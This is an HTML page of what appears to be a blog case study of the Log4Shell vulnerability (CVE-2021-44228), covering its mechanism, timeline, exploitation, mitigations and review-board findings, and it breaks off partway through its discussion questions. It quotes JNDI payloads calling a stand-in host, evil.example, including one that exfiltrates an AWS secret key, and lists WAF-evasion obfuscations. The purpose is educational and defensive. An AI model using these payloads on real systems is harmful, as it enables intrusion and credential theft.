@@ -1,0 +1,516 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Case study: Log4Shell, the logging bug that broke the internet&#x27;s December · The Daily Commit</title>
+  <meta name="description" content="A case study of CVE-2021-44228 (Log4Shell), the remote code execution flaw in Apache Log4j 2 disclosed in December 2021. Covers how message lookups and JNDI turned a log line into code execution, the timeline from Alibaba&#x27;s report to four patched releases, exploitation in the wild and WAF evasion, why finding every copy was the hardest part, the follow-up CVEs, the US Cyber Safety Review Board&#x27;s findings (an &quot;endemic&quot; vulnerability, 33,000 hours at one department), and lessons for logging, dependencies, egress control, SBOMs and open source maintenance.">
+  <script>try{var t=localStorage.getItem('dc-theme'),s=localStorage.getItem('dc-size');if(t)document.documentElement.dataset.theme=t;if(s)document.documentElement.style.setProperty('--read-size',s+'px')}catch(e){}</script>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Newsreader:ital,opsz,wght@0,6..72,400;0,6..72,500;0,6..72,600;1,6..72,400&family=Instrument+Sans:wght@400;500;600&family=JetBrains+Mono:wght@400;500&display=swap">
+  <link rel="stylesheet" href="/style.css">
+</head>
+<body>
+  <header class="hdr"><div class="wrap hdr-in">
+      <a class="brand" href="/">The Daily Commit<i>.</i></a>
+      <nav class="nav" aria-label="Sections">
+        <a href="/">Today</a>
+        <a href="/reading/" aria-current="page">Archive</a>
+        <a href="/topics/">Topics</a>
+        <a href="/news/">AI News</a>
+        <a href="/ai-first/">AI First</a>
+      </nav>
+      <div class="tools">
+        <button type="button" class="icon-btn" data-settings aria-label="Reading settings" aria-expanded="false" aria-controls="settings">Aa</button>
+        <div class="pop" id="settings" hidden>
+          <div><div class="kicker" style="margin-bottom:8px">Text size</div><div class="seg"><button type="button" data-size="17">S</button><button type="button" data-size="19">M</button><button type="button" data-size="21">L</button><button type="button" data-size="23">XL</button></div></div>
+          <div><div class="kicker" style="margin-bottom:8px">Theme</div><div class="swatches"><button type="button" class="swatch" data-theme-pick="paper" style="background:#f7f4ee;color:#25211c">Paper</button><button type="button" class="swatch" data-theme-pick="sepia" style="background:#f1e7d6;color:#3a2e21">Sepia</button><button type="button" class="swatch" data-theme-pick="night" style="background:#191714;color:#e9e3d8">Night</button></div></div>
+          <button type="button" class="mono muted" data-theme-pick="" style="text-align:left">Match my system</button>
+        </div>
+      </div>
+  </div></header>
+
+  <main>
+    <div class="progress"></div>
+    <div class="rbar"><div class="wrap rbar-in">
+      <a class="link-btn mono" href="/reading/" style="font-size:12px"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M19 12H5M11 6l-6 6 6 6"/></svg>Archive</a>
+      <span class="mono muted now" data-now>Case study: Log4Shell, the logging bug that broke the internet&#x27;s December</span>
+      <button type="button" class="mono resume" data-resume hidden></button>
+      <span class="mono left"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg><span data-left>13 min left</span></span>
+    </div></div>
+    <div class="wrap reader-grid">
+      <nav class="toc" aria-label="Contents">
+        <div class="kicker" style="margin-bottom:12px">Contents</div>
+        <a href="#background-log4j-and-lookups">Background: Log4j and
+lookups</a><a href="#from-a-log-line-to-code-execution">From a log line to code
+execution</a><a href="#timeline">Timeline</a><a href="#exploitation-and-evasion">Exploitation and evasion</a><a href="#the-hardest-part-finding-it">The hardest part: finding
+it</a><a href="#mitigations-that-worked-and-didnt">Mitigations that worked
+(and didn’t)</a><a href="#what-the-csrb-recommended">What the CSRB recommended</a><a href="#lessons-for-engineers">Lessons for engineers</a><a href="#key-takeaways">Key takeaways</a><a href="#discussion-questions">Discussion questions</a><a href="#sources">Sources</a>
+        <div class="mono muted" style="margin-top:18px" data-pct>0% · 13 min left</div>
+      </nav>
+      <article class="article" data-slug="log4shell-case-study" data-minutes="13">
+        <div class="kicker acc" style="margin-bottom:18px"><a href="/topics/case-study.html">Case Study</a> · December 28, 2026 · 13 min</div>
+        <h1>Case study: Log4Shell, the logging bug that broke the internet&#x27;s December</h1>
+        <p class="dek">A case study of CVE-2021-44228 (Log4Shell), the remote code execution flaw in Apache Log4j 2 disclosed in December 2021. Covers how message lookups and JNDI turned a log line into code execution, the timeline from Alibaba&#x27;s report to four patched releases, exploitation in the wild and WAF evasion, why finding every copy was the hardest part, the follow-up CVEs, the US Cyber Safety Review Board&#x27;s findings (an &quot;endemic&quot; vulnerability, 33,000 hours at one department), and lessons for logging, dependencies, egress control, SBOMs and open source maintenance.</p>
+<p>On 9 December 2021, a proof of concept appeared publicly for a flaw
+in Apache Log4j 2, the most widely used logging library in the Java
+ecosystem. If an attacker could get a string like
+<code>${jndi:ldap://attacker.example/a}</code> into anything a
+vulnerable application logged (a User-Agent header, a username, a chat
+message in Minecraft), Log4j would reach out to the attacker’s server
+and could end up running the attacker’s code. The flaw, CVE-2021-44228,
+nicknamed <strong>Log4Shell</strong>, got the maximum CVSS score of
+10.0. Within days, attackers were scanning the whole internet;
+Cloudflare was blocking tens of thousands of exploit attempts per
+minute. For defenders, the hard part wasn’t the patch, which was small.
+It was finding every place Log4j was running: deep in dependency trees,
+inside fat JARs, in vendor appliances and in forgotten services. The US
+Cyber Safety Review Board later called it an “endemic vulnerability”
+that will remain in systems for years. This case study explains how the
+bug worked, how the response unfolded, and what it teaches about
+building and operating software.</p>
+<h2 id="background-log4j-and-lookups">1. Background: Log4j and
+lookups</h2>
+<p>Log4j 2 is an Apache Software Foundation project, a rewrite of the
+original Log4j, used directly or indirectly by an enormous number of
+Java applications, frameworks and products: web apps, Elasticsearch,
+Kafka tooling, Minecraft servers, enterprise software and network
+appliances. Like most logging libraries, it formats messages with
+parameters: <code>log.info("User-Agent: {}", userAgent)</code>.</p>
+<p>Log4j 2 also supports <strong>lookups</strong>, a template syntax
+<code>${prefix:name}</code> that is replaced with a value when the
+message is processed. <code>${java:version}</code> inserts the Java
+version; <code>${env:HOME}</code> inserts an environment variable;
+<code>${date:...}</code> a formatted date. Lookups are useful in
+configuration files, for example to put a hostname in a log file
+path.</p>
+<p>The crucial detail: Log4j evaluated lookups not only in configuration
+but <strong>inside the formatted log message itself</strong>, including
+the parts that came from parameters. So if <code>userAgent</code>
+contained <code>${java:version}</code>, the log line would show the Java
+version. The application developer never asked for template evaluation
+of user input; it happened inside the library.</p>
+<p>In 2013, version 2.0-beta9 added a <strong>JNDI lookup</strong>
+(ticket LOG4J2-313), as John Graham-Cumming’s Cloudflare explainer
+notes. JNDI (Java Naming and Directory Interface) is a Java API for
+looking up objects from naming and directory services such as LDAP, RMI
+and DNS. <code>${jndi:ldap://example.com/a}</code> tells Log4j to query
+that LDAP server and use the object it returns.</p>
+<h2 id="from-a-log-line-to-code-execution">2. From a log line to code
+execution</h2>
+<p>Put those together and you get the attack chain:</p>
+<figure class="diagram"><svg viewBox="0 0 760 420" role="img" aria-label="The Log4Shell attack chain in five steps. 1: an attacker sends a request with a lookup string such as ${jndi:ldap://evil.example/a} in a header. 2: the application logs the header with Log4j. 3: Log4j evaluates the lookup and makes a JNDI LDAP request to the attacker's server. 4: the LDAP server returns a reference to a remote Java class or a serialized object. 5: the JVM loads and runs it, giving remote code execution. Defences are shown under each step: WAF rules and input filtering, upgrading Log4j or removing the JndiLookup class, egress filtering that blocks outbound LDAP, modern Java defaults that refuse remote codebases, and inventories such as SBOMs to find every copy." font-size="13"><defs><marker id="l41228" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0,0 L10,5 L0,10 z" fill="var(--cds-chart-axis)"></path></marker></defs>
+<text x="24" y="28" font-size="15" font-weight="600" fill="var(--cds-text-primary)">Log4Shell: from one logged header to remote code execution</text>
+<text x="24" y="50" font-size="11.5" fill="var(--cds-text-secondary)">Every step had a defence; most organisations were missing several. Breaking any link in the chain stops the attack.</text>
+<rect x="24" y="74" width="132" height="98" rx="8" fill="var(--cds-chart-categorical-3)" fill-opacity="0.15" stroke="var(--cds-chart-categorical-3)" stroke-width="1.2"></rect>
+<text x="90.0" y="96" text-anchor="middle" font-size="11.5" font-weight="600" fill="var(--cds-text-primary)">1. Attacker sends</text>
+<text x="90.0" y="118" text-anchor="middle" font-size="10" font-family="ui-monospace, monospace" fill="var(--cds-text-secondary)">User-Agent:</text>
+<text x="90.0" y="133" text-anchor="middle" font-size="10" font-family="ui-monospace, monospace" fill="var(--cds-text-secondary)">${jndi:ldap://</text>
+<text x="90.0" y="148" text-anchor="middle" font-size="10" font-family="ui-monospace, monospace" fill="var(--cds-text-secondary)">evil.example/a}</text>
+<line x1="156" y1="123.0" x2="168" y2="123.0" stroke="var(--cds-chart-axis)" stroke-width="1.3" marker-end="url(#l41228)"></line>
+<rect x="169" y="74" width="132" height="98" rx="8" fill="var(--cds-chart-categorical-2)" fill-opacity="0.15" stroke="var(--cds-chart-categorical-2)" stroke-width="1.2"></rect>
+<text x="235.0" y="96" text-anchor="middle" font-size="11.5" font-weight="600" fill="var(--cds-text-primary)">2. App logs it</text>
+<text x="235.0" y="118" text-anchor="middle" font-size="10" font-family="ui-monospace, monospace" fill="var(--cds-text-secondary)">log.info("UA: {}",</text>
+<text x="235.0" y="133" text-anchor="middle" font-size="10" font-family="ui-monospace, monospace" fill="var(--cds-text-secondary)">ua) — any field,</text>
+<text x="235.0" y="148" text-anchor="middle" font-size="10" font-family="ui-monospace, monospace" fill="var(--cds-text-secondary)">any service, later</text>
+<line x1="301" y1="123.0" x2="313" y2="123.0" stroke="var(--cds-chart-axis)" stroke-width="1.3" marker-end="url(#l41228)"></line>
+<rect x="314" y="74" width="132" height="98" rx="8" fill="var(--cds-chart-categorical-4)" fill-opacity="0.15" stroke="var(--cds-chart-categorical-4)" stroke-width="1.2"></rect>
+<text x="380.0" y="96" text-anchor="middle" font-size="11.5" font-weight="600" fill="var(--cds-text-primary)">3. Log4j looks up</text>
+<text x="380.0" y="118" text-anchor="middle" font-size="10" font-family="ui-monospace, monospace" fill="var(--cds-text-secondary)">evaluates ${...}</text>
+<text x="380.0" y="133" text-anchor="middle" font-size="10" font-family="ui-monospace, monospace" fill="var(--cds-text-secondary)">in the message;</text>
+<text x="380.0" y="148" text-anchor="middle" font-size="10" font-family="ui-monospace, monospace" fill="var(--cds-text-secondary)">JNDI → LDAP query</text>
+<line x1="446" y1="123.0" x2="458" y2="123.0" stroke="var(--cds-chart-axis)" stroke-width="1.3" marker-end="url(#l41228)"></line>
+<rect x="459" y="74" width="132" height="98" rx="8" fill="var(--cds-chart-categorical-3)" fill-opacity="0.15" stroke="var(--cds-chart-categorical-3)" stroke-width="1.2"></rect>
+<text x="525.0" y="96" text-anchor="middle" font-size="11.5" font-weight="600" fill="var(--cds-text-primary)">4. Attacker LDAP</text>
+<text x="525.0" y="118" text-anchor="middle" font-size="10" font-family="ui-monospace, monospace" fill="var(--cds-text-secondary)">replies with a</text>
+<text x="525.0" y="133" text-anchor="middle" font-size="10" font-family="ui-monospace, monospace" fill="var(--cds-text-secondary)">Reference to a</text>
+<text x="525.0" y="148" text-anchor="middle" font-size="10" font-family="ui-monospace, monospace" fill="var(--cds-text-secondary)">remote class</text>
+<line x1="591" y1="123.0" x2="603" y2="123.0" stroke="var(--cds-chart-axis)" stroke-width="1.3" marker-end="url(#l41228)"></line>
+<rect x="604" y="74" width="132" height="98" rx="8" fill="var(--cds-chart-categorical-3)" fill-opacity="0.15" stroke="var(--cds-chart-categorical-3)" stroke-width="1.2"></rect>
+<text x="670.0" y="96" text-anchor="middle" font-size="11.5" font-weight="600" fill="var(--cds-text-primary)">5. JVM runs it</text>
+<text x="670.0" y="118" text-anchor="middle" font-size="10" font-family="ui-monospace, monospace" fill="var(--cds-text-secondary)">loads class from</text>
+<text x="670.0" y="133" text-anchor="middle" font-size="10" font-family="ui-monospace, monospace" fill="var(--cds-text-secondary)">attacker server:</text>
+<text x="670.0" y="148" text-anchor="middle" font-size="10" font-family="ui-monospace, monospace" fill="var(--cds-text-secondary)">code execution</text>
+<text x="24" y="202" font-size="11.5" font-weight="600" fill="var(--cds-text-primary)">Defence at each link</text>
+<rect x="24" y="212" width="132" height="86" rx="8" fill="var(--cds-chart-categorical-1)" fill-opacity="0.13" stroke="var(--cds-chart-categorical-1)" stroke-width="1.2"></rect>
+<text x="90.0" y="232" text-anchor="middle" font-size="11" font-weight="600" fill="var(--cds-text-primary)">WAF / input rules</text>
+<text x="90.0" y="252" text-anchor="middle" font-size="9.8" fill="var(--cds-text-secondary)">block ${jndi, but</text>
+<text x="90.0" y="266" text-anchor="middle" font-size="9.8" fill="var(--cds-text-secondary)">attackers evaded with</text>
+<text x="90.0" y="280" text-anchor="middle" font-size="9.8" fill="var(--cds-text-secondary)">${lower:j}, ${::-j}</text>
+<line x1="90.0" y1="174" x2="90.0" y2="196" stroke="var(--cds-chart-axis)" stroke-width="1" stroke-dasharray="3 3"></line>
+<rect x="169" y="212" width="132" height="86" rx="8" fill="var(--cds-chart-categorical-1)" fill-opacity="0.13" stroke="var(--cds-chart-categorical-1)" stroke-width="1.2"></rect>
+<text x="235.0" y="232" text-anchor="middle" font-size="11" font-weight="600" fill="var(--cds-text-primary)">Sanitise what you log</text>
+<text x="235.0" y="252" text-anchor="middle" font-size="9.8" fill="var(--cds-text-secondary)">encode or strip</text>
+<text x="235.0" y="266" text-anchor="middle" font-size="9.8" fill="var(--cds-text-secondary)">untrusted input;</text>
+<text x="235.0" y="280" text-anchor="middle" font-size="9.8" fill="var(--cds-text-secondary)">structured logging</text>
+<line x1="235.0" y1="174" x2="235.0" y2="196" stroke="var(--cds-chart-axis)" stroke-width="1" stroke-dasharray="3 3"></line>
+<rect x="314" y="212" width="132" height="86" rx="8" fill="var(--cds-chart-categorical-1)" fill-opacity="0.13" stroke="var(--cds-chart-categorical-1)" stroke-width="1.2"></rect>
+<text x="380.0" y="232" text-anchor="middle" font-size="11" font-weight="600" fill="var(--cds-text-primary)">Patch Log4j</text>
+<text x="380.0" y="252" text-anchor="middle" font-size="9.8" fill="var(--cds-text-secondary)">2.15 off by default,</text>
+<text x="380.0" y="266" text-anchor="middle" font-size="9.8" fill="var(--cds-text-secondary)">2.16 removed lookups,</text>
+<text x="380.0" y="280" text-anchor="middle" font-size="9.8" fill="var(--cds-text-secondary)">2.17.1 final round</text>
+<line x1="380.0" y1="174" x2="380.0" y2="196" stroke="var(--cds-chart-axis)" stroke-width="1" stroke-dasharray="3 3"></line>
+<rect x="459" y="212" width="132" height="86" rx="8" fill="var(--cds-chart-categorical-1)" fill-opacity="0.13" stroke="var(--cds-chart-categorical-1)" stroke-width="1.2"></rect>
+<text x="525.0" y="232" text-anchor="middle" font-size="11" font-weight="600" fill="var(--cds-text-primary)">Egress filtering</text>
+<text x="525.0" y="252" text-anchor="middle" font-size="9.8" fill="var(--cds-text-secondary)">servers should not</text>
+<text x="525.0" y="266" text-anchor="middle" font-size="9.8" fill="var(--cds-text-secondary)">open LDAP/RMI/DNS</text>
+<text x="525.0" y="280" text-anchor="middle" font-size="9.8" fill="var(--cds-text-secondary)">to the internet</text>
+<line x1="525.0" y1="174" x2="525.0" y2="196" stroke="var(--cds-chart-axis)" stroke-width="1" stroke-dasharray="3 3"></line>
+<rect x="604" y="212" width="132" height="86" rx="8" fill="var(--cds-chart-categorical-1)" fill-opacity="0.13" stroke="var(--cds-chart-categorical-1)" stroke-width="1.2"></rect>
+<text x="670.0" y="232" text-anchor="middle" font-size="11" font-weight="600" fill="var(--cds-text-primary)">Runtime defaults</text>
+<text x="670.0" y="252" text-anchor="middle" font-size="9.8" fill="var(--cds-text-secondary)">newer JDKs refuse</text>
+<text x="670.0" y="266" text-anchor="middle" font-size="9.8" fill="var(--cds-text-secondary)">remote codebases;</text>
+<text x="670.0" y="280" text-anchor="middle" font-size="9.8" fill="var(--cds-text-secondary)">gadgets still risky</text>
+<line x1="670.0" y1="174" x2="670.0" y2="196" stroke="var(--cds-chart-axis)" stroke-width="1" stroke-dasharray="3 3"></line>
+<rect x="24" y="318" width="712" height="64" rx="8" fill="var(--cds-chart-categorical-5)" fill-opacity="0.12" stroke="var(--cds-chart-categorical-5)" stroke-width="1.2"></rect>
+<text x="380" y="340" text-anchor="middle" font-size="11.5" font-weight="600" fill="var(--cds-text-primary)">Underneath all of it: knowing where log4j-core is</text>
+<text x="380" y="358" text-anchor="middle" font-size="10" fill="var(--cds-text-secondary)">transitive dependencies, shaded and fat JARs, vendor appliances, old images. The CSRB found many organisations could not find vulnerable code quickly;</text>
+<text x="380" y="372" text-anchor="middle" font-size="10" fill="var(--cds-text-secondary)">one US cabinet department reported 33,000 hours of response work. SBOMs and artefact scanning turn a hunt into a query.</text>
+<text x="24" y="404" font-size="10.5" fill="var(--cds-text-secondary)">Timeline: reported to Apache 24 Nov 2021; first exploit attempts seen by Cloudflare 1 Dec; public 9-10 Dec; 2.15.0, 2.16.0, 2.17.0, 2.17.1 by 28 Dec.</text>
+</svg></figure>
+<ol type="1">
+<li><strong>The attacker sends input</strong> containing a lookup, for
+example in an HTTP header:
+<code>User-Agent: ${jndi:ldap://evil.example/a}</code>. Any field that
+might be logged works: usernames, search terms, form fields, chat
+messages, device names.</li>
+<li><strong>The application logs it</strong>, perhaps on a different
+service, hours later, deep in a pipeline that processes the data.</li>
+<li><strong>Log4j evaluates the lookup</strong> in the message and makes
+a JNDI request: an outbound LDAP connection from the server to the
+attacker’s host.</li>
+<li><strong>The attacker’s LDAP server responds</strong> with a JNDI
+reference pointing to a Java class hosted on an attacker-controlled web
+server, or with a serialized Java object.</li>
+<li><strong>The JVM loads and executes it</strong>, or deserializes the
+object, which can trigger code through “gadget” classes on the
+application’s classpath. The attacker now runs code with the
+application’s privileges.</li>
+</ol>
+<p>Even where step 5 was blocked, step 3 alone leaked information: an
+attacker could use
+<code>${jndi:ldap://evil.example/${env:AWS_SECRET_ACCESS_KEY}}</code> to
+exfiltrate environment variables in the lookup’s hostname or path, or
+simply use a DNS lookup to confirm a target was vulnerable.</p>
+<p>Three properties made this unusually bad:</p>
+<ul>
+<li><strong>Trivial to exploit.</strong> One string, no authentication,
+no memory corruption, no knowledge of the target.</li>
+<li><strong>Huge reach.</strong> The vulnerable input could travel
+through queues and databases and be logged by a completely different,
+internal system, so perimeter scanning didn’t show the real
+exposure.</li>
+<li><strong>Ubiquity.</strong> Log4j was a transitive dependency of a
+large share of Java software, often without the application team
+knowing.</li>
+</ul>
+<h2 id="timeline">3. Timeline</h2>
+<p>The Cyber Safety Review Board’s report and Apache’s security page
+give the key dates:</p>
+<ul>
+<li><strong>24 November 2021:</strong> a security engineer from the
+Alibaba Cloud Security team reports the issue to the Apache Log4j team
+by email.</li>
+<li><strong>1 December onwards:</strong> Cloudflare later reported
+seeing exploit attempts in its logs on 1 December, more than a week
+before public disclosure, so someone was already using the
+technique.</li>
+<li><strong>5-6 December:</strong> a fix is committed and tagged as a
+release candidate.</li>
+<li><strong>9 December:</strong> the issue becomes public, including a
+proof of concept. Cloudflare saw the first exploitation attempt after
+public disclosure nine minutes later.</li>
+<li><strong>10 December:</strong> Log4j <strong>2.15.0</strong> is
+published and the CVE becomes public. 2.15.0 disables message lookups by
+default.</li>
+<li><strong>13-14 December:</strong> a second issue,
+<strong>CVE-2021-45046</strong>, shows the 2.15.0 fix was incomplete in
+some non-default configurations (context lookups in pattern layouts such
+as <code>$${ctx:loginId}</code>). Initially rated moderate (3.7), it was
+raised to <strong>critical (9.0)</strong> when remote code execution was
+shown possible. <strong>2.16.0</strong> removes message lookups entirely
+and disables JNDI by default.</li>
+<li><strong>17-18 December:</strong> <strong>CVE-2021-45105</strong>, a
+denial of service via unbounded recursion in lookups (CVSS 5.9), fixed
+in <strong>2.17.0</strong>.</li>
+<li><strong>28 December:</strong> <strong>CVE-2021-44832</strong>,
+remote code execution through the JDBC Appender for an attacker who can
+modify logging configuration (CVSS 6.6), fixed in
+<strong>2.17.1</strong>. Backports covered Java 7 (2.12.x) and Java 6
+(2.3.x).</li>
+</ul>
+<p>So in under three weeks, teams that had patched to 2.15.0 had to
+patch again to 2.16.0, again to 2.17.0 and again to 2.17.1. Every round
+meant rebuilding and redeploying every affected service, and waiting on
+every vendor.</p>
+<h2 id="exploitation-and-evasion">4. Exploitation and evasion</h2>
+<p>Attackers moved fast. Cloudflare’s 14 December analysis shows the
+mean number of blocked exploit requests per minute across its network
+rising from about 5,500 on 10 December to about 27,000 on 12 December.
+Payloads appeared in User-Agent, Referer and URL parameters, and
+attackers quickly sprayed them into any field that might be logged.</p>
+<p>Web application firewall rules that blocked the literal string
+<code>${jndi:</code> were evaded within hours, because the lookup
+language itself could be used for obfuscation:</p>
+<ul>
+<li><code>${lower:J}</code> evaluates to <code>j</code>, so
+<code>${${lower:j}ndi:...}</code> spells “jndi” without the literal
+string.</li>
+<li><code>${env:NOTSET:-j}</code> returns the default value
+<code>j</code> when the variable doesn’t exist.</li>
+<li><code>${::-j}</code> uses an empty lookup with a default.</li>
+<li>Nesting allowed endless combinations:
+<code>${${::-j}${::-n}${::-d}${::-i}:...}</code>.</li>
+</ul>
+<p>Cloudflare’s advice was to treat any <code>${</code> in untrusted
+input as suspicious, and it sanitised its own logs by rewriting
+<code>${</code> to <code>x{</code>. The episode is a good illustration
+of why WAFs are a mitigation and not a fix: when the vulnerable
+component has its own expression language, attackers can use it to
+rewrite their payloads faster than you can write rules.</p>
+<p>Observed payloads ranged from scanning and DNS callbacks to
+cryptocurrency miners, botnet malware, and later ransomware and
+state-linked intrusion attempts. Minecraft servers and clients were
+among the first widely exploited targets, because chat messages were
+logged.</p>
+<h2 id="the-hardest-part-finding-it">5. The hardest part: finding
+it</h2>
+<p>The fix in code was small: upgrade one library, or delete one class.
+The response was enormous because organisations had to answer a
+deceptively simple question: <strong>where are we running log4j-core
+2.x?</strong></p>
+<p>That was hard because:</p>
+<ul>
+<li><strong>Transitive dependencies.</strong> Most applications didn’t
+depend on Log4j directly; a framework or library did, sometimes several
+layers down.</li>
+<li><strong>Shaded and fat JARs.</strong> Many applications bundle
+dependencies into one JAR, sometimes renaming packages (“shading”), so a
+filename search for <code>log4j-core-2.14.1.jar</code> misses them.
+Scanners had to look inside archives, recursively, and match class
+files.</li>
+<li><strong>Vendor products.</strong> Appliances, commercial software
+and SaaS tools included Log4j, and customers could only wait for vendor
+advisories and patches. Lists of affected vendors ran to hundreds of
+entries.</li>
+<li><strong>Forgotten systems.</strong> Old internal tools, test
+environments, build servers and container images no one had rebuilt in
+years.</li>
+<li><strong>Data paths.</strong> Even after patching edge services,
+attacker strings stored in databases or queues could be logged later by
+an unpatched internal system.</li>
+</ul>
+<p>The CSRB’s report captures the cost: “one federal cabinet department
+reported dedicating <strong>33,000 hours</strong> to Log4j vulnerability
+response.” Many organisations told the board they couldn’t quickly
+determine where vulnerable code was. The board’s headline finding is
+that Log4j is an <strong>endemic vulnerability</strong>: vulnerable
+instances will remain in systems for years, perhaps a decade or more. It
+also noted it was not aware of significant Log4j-based attacks on
+critical infrastructure systems, which it partly credited to the scale
+of the response.</p>
+<h2 id="mitigations-that-worked-and-didnt">6. Mitigations that worked
+(and didn’t)</h2>
+<p>In order of effectiveness:</p>
+<ul>
+<li><strong>Upgrade Log4j</strong> to a fixed version (ultimately 2.17.1
+on Java 8, 2.12.4 on Java 7, 2.3.2 on Java 6). This is the real
+fix.</li>
+<li><strong>Remove the <code>JndiLookup</code> class</strong> from the
+JAR
+(<code>zip -q -d log4j-core-*.jar org/apache/logging/log4j/core/lookup/JndiLookup.class</code>),
+a widely recommended stopgap when you couldn’t rebuild quickly,
+including inside vendor products where support allowed.</li>
+<li><strong>The <code>formatMsgNoLookups</code> flag</strong>
+(<code>-Dlog4j2.formatMsgNoLookups=true</code> or an environment
+variable) for 2.10 and later was the first widely shared mitigation, but
+it didn’t cover all code paths (the gap behind CVE-2021-45046) and
+didn’t exist in older versions. Apache later withdrew it as a sufficient
+mitigation.</li>
+<li><strong>Egress filtering.</strong> Servers that couldn’t open
+outbound connections to arbitrary internet hosts on LDAP, RMI or other
+ports couldn’t fetch the attacker’s payload. Organisations with
+default-deny egress were far less exposed, even before patching.
+DNS-based data exfiltration still often worked, because DNS egress is
+rarely restricted.</li>
+<li><strong>Newer Java runtimes.</strong> Since 2018-era Java 8 updates,
+JNDI no longer loads remote classes from LDAP references by default
+(<code>trustURLCodebase</code> defaults to false). That blocked the
+simplest path to step 5, but attackers could still use deserialization
+gadgets on the classpath, and information leakage via lookups still
+worked. It helped; it wasn’t sufficient.</li>
+<li><strong>WAF rules.</strong> Bought time and reduced noise, but were
+evaded quickly, as section 4 shows, and couldn’t protect internal
+systems that logged data from other sources.</li>
+</ul>
+<h2 id="what-the-csrb-recommended">7. What the CSRB recommended</h2>
+<p>The Cyber Safety Review Board, created by a 2021 US executive order,
+made Log4j its first review, published in July 2022 after engaging with
+nearly 80 organisations and individuals. Its 19 recommendations fall
+into four groups:</p>
+<ol type="1">
+<li><strong>Address continued risks of Log4j</strong>: keep finding and
+upgrading vulnerable instances, and be ready to keep doing so for
+years.</li>
+<li><strong>Drive existing best practices</strong>: asset and software
+inventories, vulnerability response programmes, documented processes for
+triage and patching, and coordinated disclosure.</li>
+<li><strong>Build a better software ecosystem</strong>: secure
+development training for developers, improving the security of open
+source projects, <strong>software bills of materials (SBOMs)</strong> so
+organisations know what components they run, and better tooling to use
+them.</li>
+<li><strong>Investments in the future</strong>: baseline requirements
+for software security, research on software transparency and security,
+and funding for critical open source.</li>
+</ol>
+<p>The board also observed that Log4j, like much critical open source,
+was maintained by a small group of volunteers, and called for more
+resources for that community. It raised concerns about a Chinese
+regulation requiring vulnerabilities to be reported to the government,
+which could give early access to unpatched flaws.</p>
+<h2 id="lessons-for-engineers">8. Lessons for engineers</h2>
+<p><strong>Treat logging as an input-processing surface.</strong> Logs
+feel passive, but a logger that interprets its input is a parser running
+on attacker-controlled data. Prefer structured logging (fields, not
+interpolated strings), encode untrusted values, and be suspicious of any
+library feature that evaluates templates or expressions on data. The
+same class of bug appears in template engines (server-side template
+injection), spreadsheet exports (CSV formula injection) and expression
+languages in frameworks.</p>
+<p><strong>Know what you run.</strong> The organisations that responded
+fastest could query an inventory: which services, images and hosts
+include <code>log4j-core</code> and at what version. That means SBOMs
+generated at build time (CycloneDX or SPDX), software composition
+analysis in CI, scanning of container registries and running hosts, and
+an asset inventory that includes vendor products. Build these before the
+next Log4Shell; you can’t build them during it.</p>
+<p><strong>Make rebuilding and redeploying cheap.</strong> Four rounds
+of patches in three weeks were survivable for teams with automated
+builds, dependency update tooling and fast deploy pipelines, and
+miserable for teams that deploy quarterly or have services nobody can
+build any more. A service you can’t rebuild is a service you can’t
+patch.</p>
+<p><strong>Default-deny egress.</strong> Most servers have no reason to
+open connections to arbitrary internet hosts. Restricting egress to
+known destinations (through proxies or network policies) turns many
+remote-code-execution bugs into failed exploits, and makes callbacks
+visible in logs.</p>
+<p><strong>Minimise features, minimise dependencies.</strong> JNDI
+lookups in log messages were a feature very few users needed, enabled by
+default for eight years. Libraries should default to the smallest safe
+feature set, and applications should prefer smaller dependency trees
+where practical. Each dependency is code you run with your
+privileges.</p>
+<p><strong>Defence in depth worked.</strong> Newer Java defaults, egress
+filtering, WAFs and least-privilege runtimes each broke part of the
+chain for some organisations. None was sufficient, but each reduced
+impact while patching caught up.</p>
+<p><strong>Support the maintainers you depend on.</strong> Critical
+infrastructure rested on volunteers who spent their December shipping
+four releases under global pressure. Funding foundations, contributing
+engineers and security reviews, and participating in initiatives like
+OpenSSF are investments in your own supply chain.</p>
+<p><strong>Plan for the long tail.</strong> Vulnerable versions will
+keep appearing in old images, vendor appliances and acquired companies’
+systems. Keep detection rules and scanning in place long after the news
+cycle ends.</p>
+<h2 id="key-takeaways">Key takeaways</h2>
+<ul>
+<li>Log4j 2 evaluated <code>${...}</code> lookups inside log messages,
+including user-supplied text. The JNDI lookup (added in 2.0-beta9, 2013)
+let a logged string make Log4j fetch and potentially execute
+attacker-controlled code: CVE-2021-44228, CVSS 10.0.</li>
+<li>Reported to Apache on 24 November 2021 by an Alibaba Cloud engineer,
+exploited from at least 1 December, public on 9-10 December; follow-up
+CVEs drove releases 2.15.0, 2.16.0, 2.17.0 and 2.17.1 within three
+weeks.</li>
+<li>Cloudflare saw blocked exploit attempts rise to about 27,000 per
+minute by 12 December; attackers used nested lookups like
+<code>${lower:j}</code> to evade WAF rules.</li>
+<li>The hardest part was inventory: transitive, shaded and
+vendor-bundled copies. One US cabinet department spent 33,000 hours on
+the response; the CSRB called Log4j “endemic.”</li>
+<li>Effective mitigations were upgrading, removing
+<code>JndiLookup</code>, egress filtering and modern Java defaults; WAFs
+and the <code>formatMsgNoLookups</code> flag were partial.</li>
+<li>Lessons: treat logging as a parser of untrusted input, keep SBOMs
+and inventories, make rebuilds cheap, deny egress by default, minimise
+features and dependencies, and fund the open source you rely on.</li>
+</ul>
+<h2 id="discussion-questions">Discussion questions</h2>
+<ol type="1">
+<li>If a Log4Shell-class vulnerability were announced in a popular
+library tomorrow, how long would it take you to list every service,
+image and vendor product that includes it? What would make that a query
+rather than a hunt?</li>
+<li>Which of your production servers can open outbound connections to
+arbitrary internet hosts today? What would default-deny egress break,
+and how would you roll it out?</li>
+<li>Where in your stack does a library interpret data as templates or
+expressions (loggers, template engines, query builders, spreadsheet
+exports)? Which of them could receive untrusted input?</li>
